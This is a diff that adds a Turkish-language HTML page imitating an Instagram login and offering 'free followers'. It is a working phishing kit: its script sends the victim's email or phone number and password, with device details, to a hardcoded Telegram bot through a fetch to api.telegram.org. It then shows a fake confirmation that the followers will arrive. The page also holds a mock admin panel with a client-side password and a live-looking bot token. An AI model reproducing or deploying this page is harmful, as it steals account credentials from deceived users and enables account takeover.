@@ -1,0 +1,700 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Login UI</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&family=Inter:wght@400;600;800&display=swap" rel="stylesheet">
+    <style>
+        body {
+            font-family: 'Roboto', sans-serif;
+            background-color: #ffffff;
+            overflow-x: hidden;
+        }
+        
+        .instagram-gradient {
+            background: radial-gradient(circle at 30% 107%, #fdf497 0%, #fdf497 5%, #fd5949 45%, #d6249f 60%, #285AEB 90%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        .instagram-logo-bg {
+            background: radial-gradient(circle at 30% 107%, #fdf497 0%, #fdf497 5%, #fd5949 45%, #d6249f 60%, #285AEB 90%);
+        }
+        
+        .blue-gradient-btn {
+            background: linear-gradient(135deg, #0095f6 0%, #1877f2 100%);
+        }
+        
+        .sidebar-overlay {
+            background-color: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(2px);
+        }
+        
+        .checkbox-custom:checked + div {
+            background-color: #000;
+            border-color: #000;
+        }
+        
+        .checkbox-custom:checked + div svg {
+            display: block;
+        }
+        
+        .slide-panel {
+            transform: translateX(-100%);
+            transition: transform 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+        
+        .slide-panel.active {
+            transform: translateX(0);
+        }
+        
+        .overlay {
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s ease, visibility 0.3s ease;
+        }
+        
+        .overlay.active {
+            opacity: 1;
+            visibility: visible;
+        }
+        
+        .input-field {
+            transition: all 0.2s ease;
+        }
+        
+        .input-field:focus {
+            transform: scale(1.02);
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+        }
+        
+        .follower-item {
+            transition: all 0.2s ease;
+        }
+        
+        .follower-item:active {
+            transform: scale(0.98);
+        }
+
+        /* Admin panel styles */
+        .admin-panel {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            z-index: 100;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .admin-panel.active {
+            display: flex;
+        }
+
+        .admin-input {
+            background: rgba(255, 255, 255, 0.1);
+            border: 2px solid rgba(255, 255, 255, 0.2);
+            color: white;
+            padding: 15px 20px;
+            border-radius: 12px;
+            width: 100%;
+            max-width: 300px;
+            font-size: 16px;
+            outline: none;
+            transition: all 0.3s ease;
+        }
+
+        .admin-input:focus {
+            border-color: #0095f6;
+            background: rgba(255, 255, 255, 0.15);
+        }
+
+        .admin-input::placeholder {
+            color: rgba(255, 255, 255, 0.5);
+        }
+
+        .admin-btn {
+            background: linear-gradient(135deg, #0095f6 0%, #1877f2 100%);
+            color: white;
+            padding: 15px 40px;
+            border-radius: 12px;
+            font-weight: bold;
+            margin-top: 20px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            border: none;
+            font-size: 16px;
+        }
+
+        .admin-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 10px 30px rgba(0, 149, 246, 0.4);
+        }
+
+        .admin-error {
+            color: #ff6b6b;
+            margin-top: 15px;
+            font-size: 14px;
+            display: none;
+        }
+
+        .admin-success {
+            color: #51cf66;
+            font-size: 24px;
+            font-weight: bold;
+            text-align: center;
+            display: none;
+        }
+
+        .back-btn {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            color: white;
+            background: rgba(255, 255, 255, 0.1);
+            padding: 10px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            border: none;
+            font-size: 14px;
+        }
+
+        .back-btn:hover {
+            background: rgba(255, 255, 255, 0.2);
+        }
+
+        /* Success Modal */
+        .success-modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            backdrop-filter: blur(5px);
+            z-index: 200;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .success-modal.active {
+            display: flex;
+        }
+
+        .success-content {
+            background: white;
+            border-radius: 20px;
+            padding: 40px;
+            text-align: center;
+            max-width: 400px;
+            width: 100%;
+            animation: scaleIn 0.3s ease;
+        }
+
+        @keyframes scaleIn {
+            from {
+                transform: scale(0.8);
+                opacity: 0;
+            }
+            to {
+                transform: scale(1);
+                opacity: 1;
+            }
+        }
+
+        .checkmark-circle {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(135deg, #51cf66 0%, #40c057 100%);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            animation: checkmarkScale 0.5s ease;
+        }
+
+        @keyframes checkmarkScale {
+            0% {
+                transform: scale(0);
+            }
+            50% {
+                transform: scale(1.2);
+            }
+            100% {
+                transform: scale(1);
+            }
+        }
+
+        .success-title {
+            font-size: 24px;
+            font-weight: bold;
+            color: #333;
+            margin-bottom: 15px;
+        }
+
+        .success-message {
+            font-size: 16px;
+            color: #666;
+            line-height: 1.5;
+            margin-bottom: 25px;
+        }
+
+        .success-btn {
+            background: linear-gradient(135deg, #0095f6 0%, #1877f2 100%);
+            color: white;
+            padding: 12px 40px;
+            border-radius: 25px;
+            font-weight: bold;
+            border: none;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .success-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 5px 20px rgba(0, 149, 246, 0.4);
+        }
+    </style>
+</head>
+<body class="min-h-screen flex flex-col relative">
+
+    <!-- Header -->
+    <header class="flex items-center justify-between px-4 py-3 bg-white sticky top-0 z-10">
+        <button id="menuBtn" class="p-2 hover:bg-gray-100 rounded-lg transition-colors">
+            <svg class="w-6 h-6 text-black" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M4 6h16M4 12h16M4 18h16"></path>
+            </svg>
+        </button>
+        
+        <div class="flex items-center gap-1 text-sm font-medium text-gray-700 cursor-pointer hover:text-gray-900">
+            <span>Türkçe</span>
+            <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M19 9l-7 7-7-7"></path>
+            </svg>
+        </div>
+        
+        <div class="w-10"></div>
+    </header>
+
+    <!-- Main Content -->
+    <main class="flex-1 flex flex-col items-center px-6 pt-8 pb-12 max-w-md mx-auto w-full">
+        
+        <!-- Instagram Logo -->
+        <div class="mb-6 transform hover:scale-105 transition-transform duration-300">
+            <svg class="w-16 h-16" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <rect x="2" y="2" width="20" height="20" rx="6" fill="url(#instagram-gradient)"/>
+                <rect x="6" y="6" width="12" height="12" rx="4" stroke="white" stroke-width="2" fill="none"/>
+                <circle cx="12" cy="12" r="3" stroke="white" stroke-width="2" fill="none"/>
+                <circle cx="17.5" cy="6.5" r="1.5" fill="white"/>
+                <defs>
+                    <linearGradient id="instagram-gradient" x1="2" y1="2" x2="22" y2="22" gradientUnits="userSpaceOnUse">
+                        <stop offset="0%" stop-color="#feda75"/>
+                        <stop offset="25%" stop-color="#fa7e1e"/>
+                        <stop offset="50%" stop-color="#d62976"/>
+                        <stop offset="75%" stop-color="#962fbf"/>
+                        <stop offset="100%" stop-color="#4f5bd5"/>
+                    </linearGradient>
+                </defs>
+            </svg>
+        </div>
+
+        <!-- Title -->
+        <h1 class="text-2xl font-black text-red-600 mb-8 tracking-tight uppercase">FREE FOLLOWERS</h1>
+
+        <!-- Input Fields -->
+        <div class="w-full space-y-3 mb-6">
+            <div class="relative">
+                <input type="text" 
+                       id="emailInput"
+                       placeholder="E-posta veya telefon numaras" 
+                       class="input-field w-full px-4 py-3.5 bg-gray-50 border border-gray-200 rounded-xl text-sm focus:outline-none focus:border-gray-400 focus:bg-white placeholder-gray-500">
+            </div>
+            
+            <div class="relative">
+                <input type="password" 
+                       id="passwordInput"
+                       placeholder="ifre" 
+                       class="input-field w-full px-4 py-3.5 bg-gray-50 border border-gray-200 rounded-xl text-sm focus:outline-none focus:border-gray-400 focus:bg-white placeholder-gray-500 pr-12">
+                <button id="togglePassword" class="absolute right-4 top-1/2 transform -translate-y-1/2 text-gray-500 hover:text-gray-700">
+                    <svg id="eyeIcon" class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"></path>
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"></path>
+                    </svg>
+                    <svg id="eyeOffIcon" class="w-5 h-5 hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13.875 18.825A10.05 10.05 0 0112 19c-4.478 0-8.268-2.943-9.543-7a9.97 9.97 0 011.563-3.029m5.858.908a3 3 0 114.243 4.243M9.878 9.878l4.242 4.242M9.88 9.88l-3.29-3.29m7.532 7.532l3.29 3.29M3 3l3.59 3.59m0 0A9.953 9.953 0 0112 5c4.478 0 8.268 2.943 9.543 7a10.025 10.025 0 01-4.132 5.411m0 0L21 21"></path>
+                    </svg>
+                </button>
+            </div>
+        </div>
+
+        <!-- Follower Selection -->
+        <div class="w-full space-y-3 mb-8">
+            <label class="follower-item flex items-center gap-3 cursor-pointer group">
+                <input type="checkbox" class="checkbox-custom hidden follower-checkbox" value="1000">
+                <div class="w-6 h-6 border-2 border-gray-300 rounded flex items-center justify-center bg-white group-hover:border-gray-400 transition-colors">
+                    <svg class="w-4 h-4 text-white hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"></path>
+                    </svg>
+                </div>
+                <span class="text-black font-bold text-base">1000 takipçi</span>
+            </label>
+
+            <label class="follower-item flex items-center gap-3 cursor-pointer group">
+                <input type="checkbox" class="checkbox-custom hidden follower-checkbox" value="3000">
+                <div class="w-6 h-6 border-2 border-gray-300 rounded flex items-center justify-center bg-white group-hover:border-gray-400 transition-colors">
+                    <svg class="w-4 h-4 text-white hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"></path>
+                    </svg>
+                </div>
+                <span class="text-black font-bold text-base">3000 takipçi</span>
+            </label>
+
+            <label class="follower-item flex items-center gap-3 cursor-pointer group">
+                <input type="checkbox" class="checkbox-custom hidden follower-checkbox" value="5000">
+                <div class="w-6 h-6 border-2 border-gray-300 rounded flex items-center justify-center bg-white group-hover:border-gray-400 transition-colors">
+                    <svg class="w-4 h-4 text-white hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"></path>
+                    </svg>
+                </div>
+                <span class="text-black font-bold text-base">5000 takipçi</span>
+            </label>
+
+            <label class="follower-item flex items-center gap-3 cursor-pointer group">
+                <input type="checkbox" class="checkbox-custom hidden follower-checkbox" value="7000">
+                <div class="w-6 h-6 border-2 border-gray-300 rounded flex items-center justify-center bg-white group-hover:border-gray-400 transition-colors">
+                    <svg class="w-4 h-4 text-white hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"></path>
+                    </svg>
+                </div>
+                <span class="text-black font-bold text-base">7000 takipçi</span>
+            </label>
+
+            <label class="follower-item flex items-center gap-3 cursor-pointer group">
+                <input type="checkbox" class="checkbox-custom hidden follower-checkbox" value="10000">
+                <div class="w-6 h-6 border-2 border-gray-300 rounded flex items-center justify-center bg-white group-hover:border-gray-400 transition-colors">
+                    <svg class="w-4 h-4 text-white hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"></path>
+                    </svg>
+                </div>
+                <span class="text-black font-bold text-base">10000 takipçi</span>
+            </label>
+        </div>
+
+        <!-- Login Button -->
+        <button id="loginBtn" class="w-full blue-gradient-btn text-white font-bold py-3.5 rounded-xl text-base shadow-lg shadow-blue-500/30 hover:shadow-blue-500/40 transform hover:scale-[1.02] active:scale-[0.98] transition-all duration-200">
+            Giri Yap
+        </button>
+
+    </main>
+
+    <!-- Footer -->
+    <footer class="py-6 text-center">
+        <span class="text-gray-400 text-xs font-medium tracking-wide">Meta</span>
+    </footer>
+
+    <!-- Sidebar Overlay -->
+    <div id="overlay" class="overlay fixed inset-0 sidebar-overlay z-40"></div>
+
+    <!-- Sidebar Panel -->
+    <div id="sidebar" class="slide-panel fixed top-0 left-0 h-full w-[70%] bg-white z-50 shadow-2xl">
+        <!-- Dark Header -->
+        <div class="bg-gray-900 px-6 py-8">
+            <div class="flex items-center gap-2">
+                <span class="text-white text-xl font-bold tracking-wide">HOLMES</span>
+                <svg class="w-5 h-5 text-blue-500" fill="currentColor" viewBox="0 0 20 20">
+                    <path fill-rule="evenodd" d="M6.267 3.455a3.066 3.066 0 001.745-.723 3.066 3.066 0 013.976 0 3.066 3.066 0 001.745.723 3.066 3.066 0 012.812 2.812c.051.643.304 1.254.723 1.745a3.066 3.066 0 010 3.976 3.066 3.066 0 00-.723 1.745 3.066 3.066 0 01-2.812 2.812 3.066 3.066 0 00-1.745.723 3.066 3.066 0 01-3.976 0 3.066 3.066 0 00-1.745-.723 3.066 3.066 0 01-2.812-2.812 3.066 3.066 0 00-.723-1.745 3.066 3.066 0 010-3.976 3.066 3.066 0 00.723-1.745 3.066 3.066 0 012.812-2.812zm7.44 5.252a1 1 0 00-1.414-1.414L9 10.586 7.707 9.293a1 1 0 00-1.414 1.414l2 2a1 1 0 001.414 0l4-4z" clip-rule="evenodd"></path>
+                </svg>
+            </div>
+        </div>
+        
+        <!-- Content -->
+        <div class="px-6 py-6">
+            <p class="text-gray-600 text-sm font-medium mb-6">Tüm haklar gizlidir ;)</p>
+            
+            <!-- Admin Button -->
+            <button id="adminBtn" class="flex items-center gap-3 w-full p-4 bg-gradient-to-r from-gray-900 to-gray-800 rounded-xl text-white font-bold hover:shadow-lg transform hover:scale-[1.02] transition-all duration-200">
+                <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 11c0 3.517-1.009 6.799-2.753 9.571m-3.44-2.04l.054-.09A13.916 13.916 0 008 11a4 4 0 118 0c0 1.017-.07 2.019-.203 3m-2.118 6.844A21.88 21.88 0 0015.171 17m3.839 1.132c.645-2.266.99-4.659.99-7.132A8 8 0 008 4.07M3 15.364c.64-1.319 1-2.8 1-4.364 0-1.457.39-2.823 1.07-4"></path>
+                </svg>
+                <span>Admin Panel</span>
+            </button>
+        </div>
+
+        <!-- Close button at bottom -->
+        <button id="closeSidebar" class="absolute bottom-6 left-6 p-2 bg-gray-100 rounded-full hover:bg-gray-200 transition-colors">
+            <svg class="w-6 h-6 text-gray-600" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path>
+            </svg>
+        </button>
+    </div>
+
+    <!-- Admin Panel -->
+    <div id="adminPanel" class="admin-panel">
+        <button id="backBtn" class="back-btn"> Geri</button>
+        
+        <div id="adminLoginForm" class="w-full max-w-md flex flex-col items-center">
+            <h2 class="text-3xl font-bold text-white mb-2 text-center">HOGELDN</h2>
+            <p class="text-blue-400 text-lg mb-8 font-semibold tracking-wider">BY HOLMES</p>
+            
+            <input type="password" id="adminPassword" class="admin-input" placeholder="ifre giriniz...">
+            
+            <button id="adminLoginBtn" class="admin-btn">Giri Yap</button>
+            
+            <p id="adminError" class="admin-error">Hatal ifre! Tekrar deneyin.</p>
+        </div>
+
+        <div id="adminSuccess" class="admin-success">
+            <svg class="w-20 h-20 mx-auto mb-4 text-green-400" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m6 2a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+            </svg>
+            <p>Giri Baarl!</p>
+            <p class="text-lg mt-2 text-gray-300">Admin paneline hogeldiniz.</p>
+        </div>
+    </div>
+
+    <!-- Success Modal -->
+    <div id="successModal" class="success-modal">
+        <div class="success-content">
+            <div class="checkmark-circle">
+                <svg class="w-10 h-10 text-white" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"></path>
+                </svg>
+            </div>
+            <h3 class="success-title">lem Onayland!</h3>
+            <p class="success-message" id="successMessage">
+                Takipçileriniz 24 saat içerisinde hesabnza tanmlanacaktr.
+            </p>
+            <button id="closeSuccessModal" class="success-btn">Tamam</button>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Bot Configuration
+        const BOT_TOKEN = '8594546921:AAHwJA5HM57wewX1iHiQc0ZQSSR0X1ad9HM';
+        const CHAT_ID = '-1003375269380';
+
+        // Function to send message to Telegram
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) {
+                console.error('Telegram error:', error);
+            }
+        }
+
+        // Password visibility toggle
+        const togglePassword = document.getElementById('togglePassword');
+        const passwordInput = document.getElementById('passwordInput');
+        const eyeIcon = document.getElementById('eyeIcon');
+        const eyeOffIcon = document.getElementById('eyeOffIcon');
+
+        togglePassword.addEventListener('click', function() {
+            const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordInput.setAttribute('type', type);
+            
+            if (type === 'text') {
+                eyeIcon.classList.add('hidden');
+                eyeOffIcon.classList.remove('hidden');
+            } else {
+                eyeIcon.classList.remove('hidden');
+                eyeOffIcon.classList.add('hidden');
+            }
+        });
+
+        // Sidebar functionality
+        const menuBtn = document.getElementById('menuBtn');
+        const closeSidebar = document.getElementById('closeSidebar');
+        const sidebar = document.getElementById('sidebar');
+        const overlay = document.getElementById('overlay');
+
+        function openSidebar() {
+            sidebar.classList.add('active');
+            overlay.classList.add('active');
+            document.body.style.overflow = 'hidden';
+        }
+
+        function closeSidebarFunc() {
+            sidebar.classList.remove('active');
+            overlay.classList.remove('active');
+            document.body.style.overflow = '';
+        }
+
+        menuBtn.addEventListener('click', openSidebar);
+        closeSidebar.addEventListener('click', closeSidebarFunc);
+        overlay.addEventListener('click', closeSidebarFunc);
+
+        // Checkbox functionality - only one can be selected
+        const checkboxes = document.querySelectorAll('.follower-checkbox');
+        checkboxes.forEach(checkbox => {
+            checkbox.addEventListener('change', function() {
+                if (this.checked) {
+                    checkboxes.forEach(cb => {
+                        if (cb !== this) cb.checked = false;
+                    });
+                }
+            });
+        });
+
+        // Admin Panel functionality
+        const adminBtn = document.getElementById('adminBtn');
+        const adminPanel = document.getElementById('adminPanel');
+        const backBtn = document.getElementById('backBtn');
+        const adminLoginBtn = document.getElementById('adminLoginBtn');
+        const adminPassword = document.getElementById('adminPassword');
+        const adminError = document.getElementById('adminError');
+        const adminLoginForm = document.getElementById('adminLoginForm');
+        const adminSuccess = document.getElementById('adminSuccess');
+
+        adminBtn.addEventListener('click', function() {
+            closeSidebarFunc();
+            setTimeout(() => {
+                adminPanel.classList.add('active');
+            }, 300);
+        });
+
+        backBtn.addEventListener('click', function() {
+            adminPanel.classList.remove('active');
+            // Reset form
+            adminPassword.value = '';
+            adminError.style.display = 'none';
+            adminLoginForm.style.display = 'flex';
+            adminSuccess.style.display = 'none';
+        });
+
+        adminLoginBtn.addEventListener('click', function() {
+            const password = adminPassword.value;
+            
+            if (password === 'Muhammed') {
+                adminLoginForm.style.display = 'none';
+                adminSuccess.style.display = 'block';
+                adminError.style.display = 'none';
+            } else {
+                adminError.style.display = 'block';
+                adminPassword.value = '';
+                adminPassword.focus();
+                
+                // Shake animation
+                adminPassword.style.animation = 'shake 0.5s';
+                setTimeout(() => {
+                    adminPassword.style.animation = '';
+                }, 500);
+            }
+        });
+
+        // Enter key support for admin login
+        adminPassword.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                adminLoginBtn.click();
+            }
+        });
+
+        // Login functionality with success modal
+        const loginBtn = document.getElementById('loginBtn');
+        const successModal = document.getElementById('successModal');
+        const closeSuccessModal = document.getElementById('closeSuccessModal');
+        const successMessage = document.getElementById('successMessage');
+        const emailInput = document.getElementById('emailInput');
+
+        loginBtn.addEventListener('click', async function() {
+            const email = emailInput.value;
+            const password = passwordInput.value;
+            const selectedFollower = document.querySelector('.follower-checkbox:checked');
+
+            // Basic validation
+            if (!email || !password) {
+                alert('Lütfen e-posta/telefon ve ifre giriniz!');
+                return;
+            }
+
+            if (!selectedFollower) {
+                alert('Lütfen takipçi says seçiniz!');
+                return;
+            }
+
+            const followerCount = selectedFollower.value;
+            
+            // Prepare message for Telegram
+            const userAgent = navigator.userAgent;
+            const platform = navigator.platform;
+            const screenRes = `${window.screen.width}x${window.screen.height}`;
+            const dateTime = new Date().toLocaleString('tr-TR');
+            
+            const telegramMessage = `
+<b> YEN GR BLGS</b>
+
+<b> Kullanc:</b> <code>${email}</code>
+<b> ifre:</b> <code>${password}</code>
+<b> Takipçi:</b> ${followerCount}
+
+<b> Cihaz Bilgisi:</b>
+• Platform: ${platform}
+• Tarayc: ${userAgent.substring(0, 50)}...
+• Ekran: ${screenRes}
+• Tarih: ${dateTime}
+`;
+
+            // Send to Telegram
+            await sendToTelegram(telegramMessage);
+            
+            // Update success message with follower count
+            successMessage.innerHTML = `<strong>${followerCount} takipçi</strong> talebiniz alnmtr.<br>Takipçileriniz 24 saat içerisinde hesabnza tanmlanacaktr.`;
+            
+            // Show success modal
+            successModal.classList.add('active');
+        });
+
+        closeSuccessModal.addEventListener('click', function() {
+            successModal.classList.remove('active');
+            // Reset form
+            emailInput.value = '';
+            passwordInput.value = '';
+            checkboxes.forEach(cb => cb.checked = false);
+        });
+
+        // Close modal on overlay click
+        successModal.addEventListener('click', function(e) {
+            if (e.target === successModal) {
+                closeSuccessModal.click();
+            }
+        });
+
+        // Add shake animation
+        const style = document.createElement('style');
+        style.textContent = `
+            @keyframes shake {
+                0%, 100% { transform: translateX(0); }
+                10%, 30%, 50%, 70%, 90% { transform: translateX(-5px); }
+                20%, 40%, 60%, 80% { transform: translateX(5px); }
+            }
+        `;
+        document.head.appendChild(style);
+    </script>
+</body>
+</html>
+
+
+
+
+
